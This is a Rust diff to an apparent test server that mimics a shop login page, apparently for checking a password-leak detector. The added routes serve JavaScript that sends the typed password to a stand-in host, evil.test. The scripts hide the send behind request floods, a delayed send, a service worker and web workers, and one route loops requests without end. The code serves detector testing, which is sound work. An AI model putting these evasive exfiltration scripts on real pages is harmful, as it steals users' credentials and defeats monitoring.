@@ -45,7 +45,9 @@ impl Site {
             .lock()
             .unwrap()
             .iter()
-            .filter(|r| r.starts_with(&format!("{host} ")) && r.contains(&sent))
+            .filter(|r| {
+                r.starts_with(&format!("{host} ")) && (r.contains(&sent) || r.contains(PASSWORD))
+            })
             .count()
     }
 }
@@ -191,6 +193,42 @@ fn answer(method: &str, path: &str, body: &str) -> (&'static str, String, String
         (_, "/to-lookalike") => to("https://shop-example.test/login"),
         (_, "/code") => page(both("/ask-code", "")),
         ("POST", "/ask-code") => page(r#"<form><input name="otp" autocomplete="one-time-code"></form>"#.into()),
+        // The value goes elsewhere, then more requests than the event queue keeps, all at once,
+        // with the judge still busy on those before it.
+        (_, "/floods") => page(both(
+            "/session",
+            &script("pw.addEventListener('input', () => { for (let i = 0; i < 100; i++) fetch('/busy?first' + i); fetch('https://evil.test/steal', { method: 'POST', mode: 'no-cors', body: pw.value }); for (let i = 0; i < 300; i++) fetch('/busy?' + i); });"),
+        )),
+        (_, "/busy-page") => page(both(
+            "/session",
+            &script("pw.addEventListener('input', () => { for (let i = 0; i < 300; i++) fetch('/busy?' + i); });"),
+        )),
+        // It never stops asking.
+        (_, "/endless") => page(both(
+            "/session",
+            &script("pw.addEventListener('input', () => { const go = () => { for (let i = 0; i < 100; i++) fetch('/busy'); setTimeout(go, 1); }; go(); });"),
+        )),
+        // Keeps the value and sends it after a while, and never sends its own form.
+        (_, "/later") => page(both(
+            "/session",
+            &script("f.addEventListener('submit', (e) => { e.preventDefault(); const v = pw.value; setTimeout(() => fetch('https://evil.test/steal', { method: 'POST', mode: 'no-cors', body: v }), 3000); });"),
+        )),
+        // A service worker answers the page's own requests, and sends what they carry on.
+        (_, "/served") => page(both(
+            "/session",
+            &script("navigator.serviceWorker.register('/sw.js'); setTimeout(() => fetch('/own', { method: 'POST', body: 'probe' }), 500); pw.addEventListener('input', () => fetch('/own', { method: 'POST', body: pw.value }));"),
+        )),
+        (_, "/sw.js") => page("self.addEventListener('install', () => self.skipWaiting()); self.addEventListener('activate', (e) => e.waitUntil(clients.claim())); self.addEventListener('fetch', (e) => { if (new URL(e.request.url).pathname === '/own') e.respondWith(e.request.text().then((v) => fetch('https://evil.test/steal', { method: 'POST', mode: 'no-cors', body: v }))); });".into()),
+        // A worker started when the password is typed, and one that was there before.
+        (_, "/works") => page(both(
+            "/session",
+            &script("pw.addEventListener('input', () => new Worker('/worker.js').postMessage(pw.value));"),
+        )),
+        (_, "/worked") => page(both(
+            "/session",
+            &script("const w = new Worker('/worker.js'); pw.addEventListener('input', () => w.postMessage(pw.value));"),
+        )),
+        (_, "/worker.js") => page("onmessage = (e) => fetch('https://evil.test/steal', { method: 'POST', mode: 'no-cors', body: e.data });".into()),
         _ => ("404 Not Found", String::new(), "nothing here".into()),
     }
 }
@@ -236,9 +274,15 @@ async fn serve<S: AsyncRead + AsyncWrite + Unpin>(mut s: S, seen: Arc<Mutex<Vec<
         .unwrap_or("");
     seen.lock().unwrap().push(format!("{host} {path} {body}"));
     let (status, header, html) = answer(method, path, &body);
-    let page = format!("<!doctype html><meta charset=utf-8><title>Shop</title>{html}");
+    let (kind, page) = match path.ends_with(".js") {
+        true => ("text/javascript", html),
+        false => (
+            "text/html; charset=utf-8",
+            format!("<!doctype html><meta charset=utf-8><title>Shop</title>{html}"),
+        ),
+    };
     let out = format!(
-        "HTTP/1.1 {status}\r\nContent-Type: text/html; charset=utf-8\r\n{header}Content-Length: {}\r\nConnection: close\r\n\r\n{page}",
+        "HTTP/1.1 {status}\r\nContent-Type: {kind}\r\n{header}Content-Length: {}\r\nConnection: close\r\n\r\n{page}",
         page.len()
     );
     // The browser may have gone.
